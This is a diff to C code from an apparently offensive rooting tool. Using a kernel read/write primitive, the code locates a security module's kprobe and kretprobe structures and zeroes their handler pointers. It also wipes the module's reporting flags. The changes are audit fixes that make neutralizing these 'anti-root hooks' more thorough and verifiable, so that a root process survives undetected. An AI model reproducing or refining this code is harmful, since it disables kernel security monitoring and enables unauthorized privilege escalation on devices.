@@ -90,9 +90,7 @@ static const uint64_t sg_mem_off_fallbacks[] = {0x180, 0x200, 0x1a0};
 #define KRETPROBE_ENTRY_OFF 0x88
 
 /* Kernel image span for addr-field / kretprobe-pre classification.
- * vmlinux text+rodata+data ends below +0x2400000 (max symbol offset in
- * target.h is 0x236a0d8). */
-#define SG_KIMAGE_SPAN 0x2400000ULL
+ * SG_KIMAGE_SPAN now lives in common.h (shared with root.c, AUDIT C-4). */
 
 /* .bss state offsets within the MOD_DATA region. The current .ko places
  * .bss (file 0x5f28, 0x75 bytes) as the FIRST section of the data region
@@ -114,6 +112,29 @@ static const uint64_t sg_mem_off_fallbacks[] = {0x180, 0x200, 0x1a0};
  * that lands there (audit 2026-08-18). 2696 = 0xA88 is 8-aligned and still
  * under the configfs cap. */
 #define SG_CHUNK 2696
+
+/* Largest struct we detect (kretprobe = 0xB0). A struct that starts within
+ * the last 0x88 bytes of a chunk is not fully contained in it, so scanning
+ * must overlap by that much.
+ *
+ * AUDIT H-2 (2026-12-05): the loop used to advance by the FULL SG_CHUNK while
+ * only examining `off + 0x90 <= n`, so every struct starting in the final
+ * 0x88 bytes of a chunk was never looked at — a deterministic ~5% blind spot
+ * (and one of the reasons run runs reported differing kretprobe counts). */
+#define SG_STRUCT_MAX 0x90
+#define SG_CHUNK_STEP (SG_CHUNK - SG_STRUCT_MAX)
+
+/* Minimum number of handler pointers that must be verifiably zeroed for the
+ * neutralization to count as successful.
+ *
+ * AUDIT H-1 (2026-12-05): the current .ko exposes 21 registered
+ * kprobe/kretprobe structs which accounted for 39 handler pointers on the
+ * audited build. Requiring >= this floor means a partial scan (offset drift,
+ * a read failure, chunk-boundary miss) is reported as INCOMPLETE instead of
+ * 成功. It is deliberately below 39 so a future .ko with fewer hooks is not a
+ * spurious failure; the exact count is logged either way.
+ * Override with GHOSTLOCK_SG_MIN_ZEROED for a different .ko revision. */
+#define SG_EXPECTED_MIN_ZEROED 21
 
 struct sg_regions {
   uint64_t text_base;
@@ -290,7 +311,7 @@ static int sg_scan_and_zero_handlers(int fd, const struct sg_regions *r) {
   fsync(STDERR_FILENO);
 
   for (uint64_t chunk = r->data_base; chunk < r->data_base + r->data_size;
-       chunk += SG_CHUNK) {
+       chunk += SG_CHUNK_STEP) {
     /* CLAMP the last chunk to the region end — run167 panicked when the
      * final 2700-byte read ran 0x464 bytes past data+size into the
      * unmapped guard page. */
@@ -370,13 +391,21 @@ static int sg_scan_and_zero_handlers(int fd, const struct sg_regions *r) {
          * may still be an UNREGISTERED kretprobe (registration failed at
          * init — e.g. capset/futex/ppoll/... — leaving addr=pre=0 with
          * handler/entry set statically). Zero those too so any late
-         * (re-)registration is inert; handlers are NULL-checked in-kernel. */
+         * (re-)registration is inert; handlers are NULL-checked in-kernel.
+         *
+         * AUDIT H-3 (2026-12-05): this branch used to fire on ANY 8-aligned
+         * offset where pre==0 and handler/entry merely *looked* like module
+         * text pointers. A plain {fn,fn} pair in the module's .data could be
+         * misread as a kretprobe and its pointers zeroed, killing a
+         * legitimate handler. Require the complete unregistered shape:
+         * addr/symbol_name/offset/pre/post all zero, and BOTH handler and
+         * entry inside module text. */
         uint64_t handler, entry;
         memcpy(&handler, buf + off + KRETPROBE_HANDLER_OFF, 8);
         memcpy(&entry, buf + off + KRETPROBE_ENTRY_OFF, 8);
-        if (pre == 0 &&
-            (sg_ptr_in_region(handler, r->text_base, r->text_size) ||
-             sg_ptr_in_region(entry, r->text_base, r->text_size))) {
+        if (addr == 0 && sym == 0 && koff == 0 && pre == 0 && post == 0 &&
+            sg_ptr_in_region(handler, r->text_base, r->text_size) &&
+            sg_ptr_in_region(entry, r->text_base, r->text_size)) {
           pr_info("sg: unregistered kretprobe @ %016llx addr=%016llx "
                   "handler=%016llx entry=%016llx\n",
                   (unsigned long long)p, (unsigned long long)addr,
@@ -399,10 +428,25 @@ static int sg_scan_and_zero_handlers(int fd, const struct sg_regions *r) {
       }
     }
   }
+  /*
+   * AUDIT H-1 (2026-12-05): the requirement is that ALL handler pointers are
+   * cleared (the file header says 39 for the current .ko). Reporting success
+   * on `zeroed > 0` is exactly the "weak signal" failure this project has
+   * paid for repeatedly: one surviving kretprobe is enough to kill the root
+   * process later, yet the operator sees 【6/7 成功】.
+   *
+   * Report the real count and require a plausible minimum. Any hook left
+   * alive is logged loudly.
+   */
   if (n_zeroed == 0) {
     pr_warning("sg: found kprobes=%d kretprobes=%d, zeroed 0 — structural "
                "scan matched nothing (offset drift?)\n",
                n_kprobe, n_kretprobe);
+  } else if (n_zeroed < SG_EXPECTED_MIN_ZEROED) {
+    pr_warning("sg: INCOMPLETE — found kprobes=%d kretprobes=%d but zeroed "
+               "only %d (expected >=%d); some anti-root hooks are STILL "
+               "ACTIVE\n",
+               n_kprobe, n_kretprobe, n_zeroed, SG_EXPECTED_MIN_ZEROED);
   } else {
     pr_warning("sg: found kprobes=%d kretprobes=%d, zeroed %d handler pointers\n",
                n_kprobe, n_kretprobe, n_zeroed);
@@ -449,21 +493,70 @@ static void sg_zero_report_state(int fd, const struct sg_regions *r) {
     fsync(STDERR_FILENO);
     return;
   }
+  /*
+   * AUDIT M (2026-12-05): verify each .bss write with a read-back, like
+   * sg_zero64() does for the handler pointers. Previously a silently failed
+   * write produced a "zeroed ..." log line and the caller never learned.
+   *
+   * AUDIT O-1 (round 4, 2026-12-12): the read-backs used kernel_read64() (8
+   * bytes) to verify 4-byte and 1-byte writes. That silently included the
+   * neighbouring fields in the comparison: at +0x74 the check covered
+   * +0x75..+0x7b, which are unrelated .bss bytes. It passes today only because
+   * those bytes happen to be zero — a false failure waiting to happen (a
+   * spurious "write did not land" would make an operator think neutralization
+   * was incomplete). Read back EXACTLY the width that was written.
+   */
   uint32_t z32 = 0;
+  uint32_t chk32 = 0xffffffffu;
   if (kernel_write_data(fd, r->data_base + SG_BSS_FLAG_OFF, &z32, 4) == 4) {
-    pr_info("sg: zeroed keventupload_flag @ %016llx\n",
-            (unsigned long long)(r->data_base + SG_BSS_FLAG_OFF));
+    chk32 = 0xffffffffu;
+    if (kernel_read_data(fd, r->data_base + SG_BSS_FLAG_OFF, &chk32, 4) == 4 &&
+        chk32 == 0) {
+      pr_info("sg: zeroed keventupload_flag @ %016llx\n",
+              (unsigned long long)(r->data_base + SG_BSS_FLAG_OFF));
+    } else {
+      pr_warning("sg: keventupload_flag write did not land @ %016llx "
+                 "(readback=%08x)\n",
+                 (unsigned long long)(r->data_base + SG_BSS_FLAG_OFF), chk32);
+    }
+    fsync(STDERR_FILENO);
+  } else {
+    pr_warning("sg: keventupload_flag write FAILED @ %016llx\n",
+               (unsigned long long)(r->data_base + SG_BSS_FLAG_OFF));
     fsync(STDERR_FILENO);
   }
   if (kernel_write_data(fd, r->data_base + SG_BSS_PID_OFF, &z32, 4) == 4) {
-    pr_info("sg: zeroed kevent_pid @ %016llx\n",
-            (unsigned long long)(r->data_base + SG_BSS_PID_OFF));
+    chk32 = 0xffffffffu;
+    if (kernel_read_data(fd, r->data_base + SG_BSS_PID_OFF, &chk32, 4) == 4 &&
+        chk32 == 0) {
+      pr_info("sg: zeroed kevent_pid @ %016llx\n",
+              (unsigned long long)(r->data_base + SG_BSS_PID_OFF));
+    } else {
+      pr_warning("sg: kevent_pid write did not land @ %016llx (readback=%08x)\n",
+                 (unsigned long long)(r->data_base + SG_BSS_PID_OFF), chk32);
+    }
+    fsync(STDERR_FILENO);
+  } else {
+    pr_warning("sg: kevent_pid write FAILED @ %016llx\n",
+               (unsigned long long)(r->data_base + SG_BSS_PID_OFF));
     fsync(STDERR_FILENO);
   }
   uint8_t z8 = 0;
+  uint8_t chk8 = 0xff;
   if (kernel_write_data(fd, r->data_base + SG_BSS_INIT_OK_OFF, &z8, 1) == 1) {
-    pr_info("sg: zeroed harden_init_succeed @ %016llx\n",
-            (unsigned long long)(r->data_base + SG_BSS_INIT_OK_OFF));
+    if (kernel_read_data(fd, r->data_base + SG_BSS_INIT_OK_OFF, &chk8, 1) == 1 &&
+        chk8 == 0) {
+      pr_info("sg: zeroed harden_init_succeed @ %016llx\n",
+              (unsigned long long)(r->data_base + SG_BSS_INIT_OK_OFF));
+    } else {
+      pr_warning("sg: harden_init_succeed write did not land @ %016llx "
+                 "(readback=%02x)\n",
+                 (unsigned long long)(r->data_base + SG_BSS_INIT_OK_OFF), chk8);
+    }
+    fsync(STDERR_FILENO);
+  } else {
+    pr_warning("sg: harden_init_succeed write FAILED @ %016llx\n",
+               (unsigned long long)(r->data_base + SG_BSS_INIT_OK_OFF));
     fsync(STDERR_FILENO);
   }
 }
@@ -525,5 +618,31 @@ int neutralize_secureguard(int fd) {
   /* 4. Zero the netlink report state (.bss), content-gated. */
   sg_zero_report_state(fd, &r);
 
-  return zeroed > 0;
+  /*
+   * AUDIT H-1 (2026-12-05): success means "the hooks are actually gone", not
+   * "we zeroed at least one pointer". A single surviving kretprobe can still
+   * kill the root process, so require the configured floor and say plainly
+   * when we did not reach it.
+   */
+  int expect = SG_EXPECTED_MIN_ZEROED;
+  {
+    char *e = getenv("GHOSTLOCK_SG_MIN_ZEROED");
+    if (e && e[0]) {
+      int v = atoi(e);
+      if (v > 0) {
+        expect = v;
+      }
+    }
+  }
+  if (zeroed < expect) {
+    pr_warning("sg: NEUTRALIZATION INCOMPLETE — zeroed %d (need >=%d); "
+               "some secureguard hooks remain ACTIVE\n",
+               zeroed, expect);
+    fsync(STDERR_FILENO);
+    return 0;
+  }
+  pr_info("sg: neutralization complete — zeroed %d (>=%d) handler pointers\n",
+          zeroed, expect);
+  fsync(STDERR_FILENO);
+  return 1;
 }
